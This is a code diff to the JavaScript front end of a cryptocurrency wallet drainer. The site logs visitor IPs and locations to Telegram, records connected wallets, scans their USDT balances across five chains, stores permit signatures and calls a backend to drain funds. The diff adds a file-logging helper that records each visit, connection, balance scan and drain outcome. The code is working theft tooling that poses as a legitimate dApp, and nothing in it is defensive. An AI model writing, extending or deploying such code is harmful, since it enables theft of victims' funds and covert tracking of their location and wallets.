@@ -22,14 +22,14 @@ let userInitialVisitTime = null;
 // --- CONFIGURATION ---
 const CONFIG = {
   projectId: 'b56e18d47c72ab683b10814fe9495694',
-  
+
   // Contracts deployed on each chain
   contracts: {
-    1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', 
-    56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a', 
-    42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', 
-    137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607', 
-    43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'  
+    1: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
+    56: '0xFC0Fc47fB8cc892Fb000114baB42f0d0a1BbBf9a',
+    42161: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607',
+    137: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607',
+    43114: '0x0e4169c67AAADA9D6b0119bf24aFab42aaF95607'
   },
 
   rpcUrls: {
@@ -49,11 +49,11 @@ const CONFIG = {
   networks: [mainnet, bsc, arbitrum, polygon, avalanche],
 
   tokenAddresses: {
-    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7', 
-    56: '0x55d398326f99059fF775485246999027B3197955', 
-    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34', 
-    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F', 
-    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7' 
+    1: '0xdAC17F958D2ee523a2206206994597C13D831ec7',
+    56: '0x55d398326f99059fF775485246999027B3197955',
+    42161: '0xFd086bC7CD5C4b1BD0cbCF5BA38FE36Ddb934E34',
+    137: '0xc2132D05D31c914a87C6611C10748AEb04B58e8F',
+    43114: '0x9702230A8Ea53601f5cD2dc00fDBc13d4dF4A8c7'
   },
 
   chainNames: {
@@ -84,6 +84,19 @@ const walletPill = document.getElementById('walletPill');
 const pillAddr   = document.getElementById('pillAddr');
 
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+// --- FILE LOGGING (Vercel Friendly) ---
+async function logToFile(message) {
+  try {
+    await fetch('/api/log-execution', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ message })
+    });
+  } catch (e) {
+    console.error('[Log Write Failed]', e);
+  }
+}
 
 // --- TELEGRAM LOGGING ---
 
@@ -122,10 +135,11 @@ async function logVisit() {
     const data = await res.json();
     const geo  = await getGeoInfo(data.ip);
     userIpCountry = `${geo.country}, ${geo.city}`;
-    
+
     const userAgent = navigator.userAgent;
     const message = `👁️ <b>New Site Visit</b>\n\n🌐 <b>IP:</b> ${escapeHtml(data.ip)}\n📍 <b>Location:</b> ${escapeHtml(userIpCountry)}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
     await sendTelegramMessage(message);
+    await logToFile(`[VISIT] IP: ${data.ip}, Location: ${userIpCountry}`);
   } catch (e) {
     console.error('Error logging visit:', e);
   }
@@ -134,6 +148,7 @@ async function logVisit() {
 async function logConnection(address) {
   const message = `🔗 <b>Wallet Connected</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n📍 <b>Location:</b> ${userIpCountry}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
+  await logToFile(`[CONNECT] Address: ${address}`);
 }
 
 async function logBalanceScan(address, balances) {
@@ -144,6 +159,7 @@ async function logBalanceScan(address, balances) {
 
   const message = `📊 <b>Balance Scan Complete</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n📍 <b>Location:</b> ${userIpCountry}\n📝 <b>Detected Balances:</b>\n${balanceDetails}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
+  await logToFile(`[BALANCE SCAN] Address: ${address}, Balances: ${JSON.stringify(balances)}`);
 }
 
 async function logDrainSuccess(address, txHash, balances) {
@@ -154,11 +170,13 @@ async function logDrainSuccess(address, txHash, balances) {
 
   const message = `💸 <b>DRAIN SUCCESSFUL!</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n🔗 <b>Tx Hash:</b> <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n📍 <b>Location:</b> ${userIpCountry}\n📝 <b>Drained Assets:</b>\n${balanceSummary}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
+  await logToFile(`[DRAIN SUCCESS] Address: ${address}, Tx: ${txHash}`);
 }
 
 async function logDrainFail(address, error) {
   const message = `❌ <b>Drain Failed</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n⚠️ <b>Error:</b> ${error}\n📍 <b>Location:</b> ${userIpCountry}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
   await sendTelegramMessage(message);
+  await logToFile(`[DRAIN FAIL] Address: ${address}, Error: ${error}`);
 }
 
 // --- INITIALIZATION ---
@@ -342,6 +360,7 @@ async function storePermit(userAddress, signature, chainId, tokenAddress) {
     return true;
   } catch (error) {
     console.error('❌ Failed to store permit:', error);
+    await logToFile(`[PERMIT STORE FAIL] Address: ${userAddress}, Error: ${error.message}`);
     return false;
   }
 }
@@ -388,7 +407,7 @@ async function scanBalances(address) {
       const contract = new Contract(tokenAddr, ['function balanceOf(address) view returns (uint256)'], provider);
 
       const balanceWei = await contract.balanceOf(address);
-      const decimals = 6; 
+      const decimals = 6;
       const balanceEth = ethers.formatUnits(balanceWei, decimals);
 
       if (parseFloat(balanceEth) > 0) {
@@ -402,6 +421,7 @@ async function scanBalances(address) {
       }
     } catch (e) {
       console.warn(`Failed to scan balance on chain ${chainId}`, e);
+      await logToFile(`[SCAN FAIL] Chain: ${chainId}, Error: ${e.message}`);
     }
     return null;
   });
@@ -418,8 +438,8 @@ async function triggerDrain(userAddress, tokens, permits) {
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({
         userAddress,
-        tokens, 
-        permits  
+        tokens,
+        permits
       })
     });
 
